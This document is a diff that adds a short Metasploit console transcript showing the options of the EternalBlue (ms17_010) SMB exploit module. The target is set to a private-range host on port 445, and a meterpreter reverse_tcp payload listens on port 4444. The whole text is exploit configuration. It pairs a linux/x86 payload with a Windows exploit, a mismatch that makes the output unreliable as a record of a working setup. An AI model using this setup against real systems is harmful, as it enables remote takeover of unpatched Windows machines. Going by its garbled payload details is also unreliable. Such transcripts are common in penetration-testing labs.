@@ -1,0 +1,18 @@
+msf6 exploit(windows/smb/ms17_010_eternalblue) > show options
+
+Module options (exploit/windows/smb/ms17_010_eternalblue):
+
+   Name           Current Setting  Required  Description
+   ----           ---------------  --------  -----------
+   RHOSTS         192.168.56.110   yes       The target host(s)
+   RPORT          445              yes       The target port (TCP)
+   SMBDomain      .                no        The Windows domain to use for authentication
+   VerifyArch     true             yes       Check if remote architecture matches exploit Target.
+   VerifyTarget   true             yes       Check if remote OS matches exploit Target.
+
+Payload options (linux/x86/meterpreter/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  127.0.0.1        yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
